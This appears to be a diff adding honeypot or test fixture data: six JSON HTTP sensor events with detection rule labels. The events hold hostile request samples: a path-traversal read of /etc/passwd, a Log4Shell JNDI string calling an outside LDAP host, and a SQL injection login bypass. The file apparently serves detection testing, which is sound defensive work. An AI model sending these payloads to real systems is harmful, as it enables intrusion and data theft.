@@ -1,0 +1,117 @@
+[
+  {
+    "schema_version": "1.0",
+    "sensor_id": "http-01",
+    "sensor_type": "honeypot_http",
+    "timestamp": "2026-10-10T09:00:01.120000Z",
+    "src_ip": "172.30.0.15",
+    "src_port": 40122,
+    "dst_port": 80,
+    "event_type": "http_probe",
+    "details": {
+      "method": "GET",
+      "path": "/.env",
+      "query": "",
+      "user_agent": "curl/8.5.0"
+    }
+  },
+  {
+    "schema_version": "1.0",
+    "sensor_id": "http-01",
+    "sensor_type": "honeypot_http",
+    "timestamp": "2026-10-10T09:00:02.340000Z",
+    "src_ip": "172.30.0.15",
+    "src_port": 40124,
+    "dst_port": 80,
+    "event_type": "http_probe",
+    "details": {
+      "method": "GET",
+      "path": "/admin",
+      "query": "",
+      "user_agent": "Mozilla/5.0 (X11; Linux x86_64)"
+    }
+  },
+  {
+    "schema_version": "1.0",
+    "sensor_id": "http-01",
+    "sensor_type": "honeypot_http",
+    "timestamp": "2026-10-10T09:00:03.560000Z",
+    "src_ip": "172.30.0.15",
+    "src_port": 40126,
+    "dst_port": 80,
+    "event_type": "login_failed",
+    "details": {
+      "method": "POST",
+      "path": "/wp-login.php",
+      "query": "",
+      "user_agent": "python-requests/2.32.0",
+      "username": "admin",
+      "password_masked": "W*********!",
+      "password_hmac": "380526465b0f6bba65f342f1749f2aa73ad2b426f68e5a0ad6f859b46be2505f",
+      "password_length": 11
+    }
+  },
+  {
+    "schema_version": "1.0",
+    "sensor_id": "http-01",
+    "sensor_type": "honeypot_http",
+    "timestamp": "2026-10-10T09:00:04.780000Z",
+    "src_ip": "172.30.0.16",
+    "src_port": 40200,
+    "dst_port": 80,
+    "event_type": "http_exploit_attempt",
+    "details": {
+      "method": "GET",
+      "path": "/index.php",
+      "query": "file=../../etc/passwd",
+      "user_agent": "Mozilla/5.0",
+      "rules": [
+        "path_traversal",
+        "local_file_inclusion"
+      ]
+    }
+  },
+  {
+    "schema_version": "1.0",
+    "sensor_id": "http-01",
+    "sensor_type": "honeypot_http",
+    "timestamp": "2026-10-10T09:00:05.900000Z",
+    "src_ip": "172.30.0.17",
+    "src_port": 40300,
+    "dst_port": 80,
+    "event_type": "http_exploit_attempt",
+    "details": {
+      "method": "GET",
+      "path": "/",
+      "query": "",
+      "user_agent": "${jndi:ldap://198.51.100.9/a}",
+      "rules": [
+        "log4shell"
+      ]
+    }
+  },
+  {
+    "schema_version": "1.0",
+    "sensor_id": "http-01",
+    "sensor_type": "honeypot_http",
+    "timestamp": "2026-10-10T09:00:06.010000Z",
+    "src_ip": "172.30.0.18",
+    "src_port": 40400,
+    "dst_port": 80,
+    "event_type": "http_exploit_attempt",
+    "details": {
+      "method": "POST",
+      "path": "/admin",
+      "query": "",
+      "user_agent": "sqlmap-lab-fixture",
+      "username": "admin' OR '1'='1",
+      "body_truncated": true,
+      "rules": [
+        "sql_injection"
+      ],
+      "password_masked": "x******9",
+      "password_hmac": "ff3084473f8d1c64103ebdddbc7b2ceef92a2e89024fc84143663213fc699c3f",
+      "password_length": 8
+    }
+  }
+]
